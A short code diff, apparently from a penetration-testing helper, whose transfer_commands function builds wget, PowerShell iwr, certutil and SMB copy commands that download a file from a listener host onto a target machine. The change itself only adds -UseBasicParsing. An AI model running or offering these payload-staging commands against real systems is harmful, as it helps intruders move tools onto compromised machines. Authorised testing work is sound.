@@ -70,7 +70,7 @@ def transfer_commands(filename: str, lhost: str, http_port: int = 8000,
             {"label": "wget", "cmd": f"wget -q {url} -O /tmp/{filename}"},
         ],
         "windows": [
-            {"label": "PowerShell (iwr)", "cmd": f"iwr -Uri {url} -OutFile $env:TEMP\\{filename}"},
+            {"label": "PowerShell (iwr)", "cmd": f"iwr -UseBasicParsing -Uri {url} -OutFile $env:TEMP\\{filename}"},
             {"label": "certutil", "cmd": f"certutil -urlcache -split -f {url} %TEMP%\\{filename}"},
             {"label": "SMB copy", "cmd": f"copy \\\\{host}\\{share}\\{filename} %TEMP%\\{filename}"},
         ],
